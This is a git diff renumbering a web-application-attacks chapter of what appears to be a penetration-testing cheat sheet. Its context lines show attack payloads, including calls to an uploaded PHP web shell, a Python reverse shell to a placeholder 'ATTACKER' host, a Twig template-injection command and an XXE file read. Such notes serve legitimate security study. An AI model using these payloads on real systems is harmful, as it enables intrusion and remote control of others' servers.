@@ -1,8 +1,8 @@
-# 06 — Web Application Attacks
+# 05 — Web Application Attacks
 
 [← Back to index](README.md)
 
-## 6.1 Local File Inclusion (LFI)
+## 5.1 Local File Inclusion (LFI)
 
 ```text
 # LFI test payloads
@@ -32,7 +32,7 @@
 #   C:/Users/Administrator/Desktop/proof.txt
 ```
 
-## 6.2 File Upload Bypass
+## 5.2 File Upload Bypass
 
 ```text
 # Extension bypass
@@ -58,7 +58,7 @@ curl 'http://TARGET/uploads/shell.php?cmd=whoami'
 curl 'http://TARGET/uploads/shell.php?cmd=id'
 ```
 
-## 6.3 Command Injection
+## 5.3 Command Injection
 
 ```bash
 # Separator payloads
@@ -79,7 +79,7 @@ $(id)
 ; python3 -c 'import socket,subprocess;s=socket.socket();s.connect(("ATTACKER",4444));subprocess.call(["/bin/bash"],stdin=s.fileno(),stdout=s.fileno(),stderr=s.fileno())'
 ```
 
-## 6.4 Server-Side Template Injection (SSTI)
+## 5.4 Server-Side Template Injection (SSTI)
 
 ```text
 # Detection payloads
@@ -97,7 +97,7 @@ ${7*7}   -> 49   (Freemarker)
 {{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}
 ```
 
-## 6.5 XXE — XML External Entity
+## 5.5 XXE — XML External Entity
 
 ```xml
 <!-- Basic XXE — read /etc/passwd -->
@@ -116,4 +116,4 @@ ${7*7}   -> 49   (Freemarker)
 
 ---
 
-[← Prev: 05 — Buffer Overflow](05-buffer-overflow.md) | [Next: 07 — SQL Injection →](07-sql-injection.md)
+[← Prev: 04 — Vulenrability Research](04-vulnerability-research.md) | [Next: 06 — SQL Injection →](06-sql-injection.md)
